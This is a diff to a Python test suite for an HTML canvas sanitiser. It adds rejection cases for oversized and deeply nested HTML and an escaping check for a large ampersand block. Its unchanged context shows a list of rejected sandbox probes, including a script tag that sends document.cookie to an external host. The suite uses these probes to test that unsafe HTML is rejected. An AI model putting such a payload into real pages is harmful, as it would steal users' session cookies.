@@ -51,6 +51,14 @@ def _head_probe(head_extra: str) -> str:
 
 
 _REJECTED: dict[str, tuple[str, str]] = {
+    "canonical_html_too_large": (
+        _probe("<pre>" + "&" * 110_000 + "</pre>"),
+        "HTML exceeds the 512KB limit.",
+    ),
+    "deeply_nested_html": (
+        _probe("<div>" * 2_000 + "Nested" + "</div>" * 2_000),
+        "HTML nesting exceeds the 128-element limit.",
+    ),
     # The 25 sandbox probes from the tool-review smoke run.
     "script_tag": (
         _probe(f"<script>fetch('{_EXTERNAL}/x?c='+document.cookie)</script>"),
@@ -390,6 +398,11 @@ async def test_unsafe_canvas_is_rejected_before_any_artifact_row_exists(
             "create_motion_html_canvas",
             _RICH_MOTION,
             ["radial-gradient(", "@keyframes draw-route", 'class="motion-frame" data-duration="5.5"', "repeatCount"],
+        ),
+        (
+            "create_html_canvas",
+            _probe("<pre>" + "&" * 100_000 + "</pre>"),
+            ["<pre>", "&amp;" * 100_000],
         ),
     ],
 )
